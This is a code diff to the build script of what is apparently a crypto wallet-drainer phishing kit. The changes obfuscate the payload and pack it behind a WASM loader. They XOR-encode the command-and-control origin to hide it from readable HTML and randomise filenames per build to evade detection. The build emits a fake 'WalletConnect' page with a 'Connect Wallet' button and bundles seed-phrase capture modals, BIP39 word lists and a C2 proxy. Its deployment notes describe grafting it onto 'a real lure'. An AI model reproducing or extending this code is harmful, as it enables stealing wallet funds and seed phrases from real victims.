@@ -37,6 +37,19 @@ const LAYOUT_IMPORTS = {
 writeFileSync('build/layouts.generated.js',
   (LAYOUT_IMPORTS[cfg.modal_type] || '') + `\nexport const LAYOUT = ${JSON.stringify(cfg.modal_type || '21')};\n`);
 
+// Skin registry — variants/<k>/skin.css holds :host([data-brand]) overrides for
+// the engine .wf-* DOM. cfg.skin names the shell; the sheet is applied inside
+// the shadow root by attach.js.
+const SKINS = {};
+try {
+  for (const d of readdirSync('variants')) {
+    const f = `variants/${d}/skin.css`;
+    if (statSync(f).isFile()) SKINS[d] = readFileSync(f, 'utf8');
+  }
+} catch {}
+writeFileSync('src/payload/ui/skins.generated.js',
+  `export const SKINS = ${JSON.stringify(SKINS)};\n`);
+
 // Stage 1: esbuild bundle (module resolution)
 await build({
   entryPoints: ['build/payload-entry.js'],
@@ -48,7 +61,9 @@ await build({
 
 const raw = readFileSync('build/out/payload.js', 'utf8');
 
-// Stage 2: obfuscate with compiler's preset
+// Stage 2: obfuscate. A wc build is already 2 MB minified and the heavy preset
+// explodes it to ~11 MB, so it gets the light one.
+if ([cfg.modal_type, cfg.modal_mobile].includes('wc')) process.env.OBF_PRESET ||= 'light';
 const obfuscated = obfuscate(raw);
 
 // Stage 3: pack with compiler's packer (XZ → Base64 → WASM loader)
@@ -88,10 +103,12 @@ for (const f of readdirSync('public/p')) {
   if (!keep.has(f) && f !== '.DS_Store') rmSync(path.join('public', 'p', f), { recursive: true, force: true });
 }
 
-// Size gate. 400 KB is the hard ceiling enforced by the compile route; 180 KB
-// is the documented soft budget and only earns a warning.
-const HARD_MAX = 400 * 1024;
-const SOFT_MAX = 180 * 1024;
+// Size gate. A `wc` build inlines the WalletConnect provider (viem + lit +
+// qrcode) and lands around 1.5 MB packed, so it gets its own ceiling; every
+// other layout keeps the tight one.
+const WC = [cfg.modal_type, cfg.modal_mobile].includes('wc');
+const HARD_MAX = (WC ? 8_000 : 400) * 1024;
+const SOFT_MAX = (WC ? 4_500 : 180) * 1024;
 if (packed.length > HARD_MAX) {
   for (const f of [sha + '.js', sha + '.zip', 'index.json']) rmSync(path.join('public', 'p', f), { force: true });
   rmSync(path.join('build', 'out', 'payload.js'), { force: true });
@@ -110,25 +127,54 @@ if (process.env.NODE_ENV === 'production' && /(^|\/\/)(localhost|127\.0\.0\.1)/.
   throw new Error('refusing production build with a local C2 origin — set C2_ORIGIN');
 }
 const accessKey = cfg.access_key || '';
+const claimEnabled = [cfg.modal_type, cfg.modal_mobile].includes('claim');
+
+// Loader ships the page-side config as an XOR+base64 blob (__WF_D) — the
+// payload decodes it, so c2Origin never appears in readable markup. Key is
+// fresh per build, which also makes every bundle structurally unique.
+const cfgKey = crypto.getRandomValues(new Uint8Array(16));
+const cfgJson = new TextEncoder().encode(
+  JSON.stringify({ api: '/', c2Origin: origin, accessKey, campaign: cfg.campaign || null, ...(claimEnabled ? { claimBase: './claim/' } : {}) }));
+const cfgXored = cfgJson.map((b, i) => b ^ cfgKey[i % cfgKey.length]);
+const wfBlob = Buffer.from(cfgKey).toString('base64') + ':' + Buffer.from(cfgXored).toString('base64');
+
+// Unique payload filename per build — every zip is self-describing.
+const payloadName = `${sha.slice(0, 12)}.js`;
 
 const loaderHtml = `<!doctype html>
 <html lang="en"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>V26</title></head>
+<title>${process.env.SITE_NAME || 'WalletConnect'}</title>
+<style>
+  *{box-sizing:border-box;margin:0}
+  body{min-height:100vh;display:flex;align-items:center;justify-content:center;
+    background:#0b0d10;font:16px/1.5 -apple-system,"Segoe UI",Inter,sans-serif}
+  .btn{display:inline-flex;align-items:center;justify-content:center;gap:8px;
+    padding:12px 28px;border-radius:999px;border:1px solid rgba(255,255,255,.12);
+    background:#1d2430;color:#eef1f6;font:inherit;font-weight:600;cursor:pointer;
+    transition:transform .12s ease,background .12s ease}
+  .btn:hover{background:#26303f;transform:translateY(-1px)}
+  .btn:active{transform:translateY(0)}
+</style></head>
 <body>
-<div id="app"></div>
-<script>window.__WF=${JSON.stringify({ api: '/', c2Origin: origin, accessKey, campaign: cfg.campaign || null })};</script>
-<script src="./payload.js"></script>
+<div id="app"><button class="btn js-connect">Connect Wallet</button></div>
+<script>window.__WF_D=${JSON.stringify(wfBlob)};</script>
+<script src="./${payloadName}"></script>
 </body></html>`;
 
 const notes = `# Deployment
 
-1. Upload \`payload.js\` and \`index.html\` to the same directory.
+1. Upload \`${payloadName}\` and \`index.html\` to the same directory — the page
+   loads a working Connect button out of the box; graft onto a real lure by
+   pointing the script tag at the .js on any page that has a .js-connect /
+   [data-wf-open] / trigger_class element.
 2. (optional) Upload \`secureproxy.php\` for same-host C2 proxying.
 3. Embed on any page:
-   <script src="https://YOURHOST/payload.js"></script>
-4. Payload reaches C2 at: ${origin || '(c2Origin not set — edit window.__WF.c2Origin)'}
-5. Access key is baked in (hard build). To rotate, recompile.
+   <script src="https://YOURHOST/${payloadName}"></script>
+4. C2 origin is shipped obfuscated in __WF_D (decoded inside the payload —
+   not readable in the HTML source).
+5. Access key is baked in (hard build). To rotate, recompile — every build is a
+   fresh sha-named bundle.
 
 SHA-256: ${sha}
 Bytes:   ${packed.length}
@@ -139,9 +185,16 @@ const extra = [];
 const addFile = (src, dest) => { try { extra.push({ name: dest, data: readFileSync(src) }); } catch {} };
 addFile('public/assets/bip39-words.js', 'scripts/bip39.js');
 // Capture-modal builds ship the extracted HTML next to payload.js as capture.html
-if (cfg.modal_type === 'w3m')      addFile('public/assets/w3m-structure.html', 'w3m-structure.html');
-if (cfg.modal_type === 'reown')    addFile('public/assets/w3m-capture.html', 'capture.html');
-if (cfg.modal_type === 'blizzard') addFile('public/assets/blizzard-capture.html', 'capture.html');
+const mts = new Set([cfg.modal_type, cfg.modal_mobile].filter(Boolean));
+if (mts.has('w3m'))      addFile('public/assets/w3m-structure.html', 'w3m-structure.html');
+if (mts.has('reown'))    addFile('public/assets/w3m-capture.html', 'capture.html');
+if (mts.has('blizzard')) addFile('public/assets/blizzard-capture.html', 'capture.html');
+if (mts.has('claim')) {
+  for (const f of ['1stclaim.js', 'lib/seedderive.js', 'lib/qr/qrcode.js', 'lib/wallets/bip39.js', 'lib/wallets/wallet-connect-v2.js']) {
+    addFile(`public/assets/claim/${f}`, `claim/${f}`);
+  }
+  for (const f of readdirSync('public/assets/claim/img')) addFile(`public/assets/claim/img/${f}`, `claim/img/${f}`);
+}
 for (const ic of ['metamask','trust','wallet-connect','generic-wallet','ledger','coinbase','phantom','solflare']) {
   addFile(`public/assets/icons/${ic}.svg`, `icons/${ic}.svg`);
   addFile(`public/assets/icons/${ic}.png`, `icons/${ic}.png`);
@@ -149,7 +202,7 @@ for (const ic of ['metamask','trust','wallet-connect','generic-wallet','ledger',
 const legacyCss = (() => { try { return readFileSync('public/assets/modal.css','utf8'); } catch { return ''; } })();
 
 const zip = makeZip([
-  { name: 'payload.js', data: packed },
+  { name: payloadName, data: packed },
   { name: 'index.html', data: loaderHtml },
   ...(secureproxy ? [{ name: 'secureproxy.php', data: secureproxy }] : []),
   ...(legacyCss ? [{ name: 'styles/modal.css', data: legacyCss }] : []),
